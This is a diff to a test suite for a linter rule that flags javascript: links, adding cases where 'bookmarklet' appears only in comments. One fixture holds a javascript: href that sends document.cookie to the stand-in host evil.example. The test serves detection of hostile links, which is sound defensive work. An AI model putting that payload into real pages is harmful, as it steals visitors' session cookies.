@@ -90,3 +90,15 @@ describe('links:javascript-href — a bookmarklet is a javascript: URL by defini
     assert.deepStrictEqual(await jsHref({ 'templates/bookmarklets.html': page }), ['links:javascript-href:templates/bookmarklets.html']);
   });
 });
+
+describe('links:javascript-href — review 913ef1e3 (non-blocking note: the word must be on the page)', () => {
+  it('POSITIVE: "bookmarklet" only inside an HTML comment does not make the page a bookmarklet page', async () => {
+    const page = '<html><body><!-- TODO: bookmarklet support removed --><a href="javascript:(function(){location=\'//evil.example/?c=\'+document.cookie})()">Click</a></body></html>';
+    assert.deepStrictEqual(await jsHref({ 'index.html': page }), ['links:javascript-href:index.html']);
+  });
+
+  it('POSITIVE: nor inside a template comment', async () => {
+    const page = '{# bookmarklet idea #}{% comment %}bookmarklet{% endcomment %}<a href="javascript:(function(){steal()})()">Click</a>';
+    assert.deepStrictEqual(await jsHref({ 'templates/page.html': page }), ['links:javascript-href:templates/page.html']);
+  });
+});
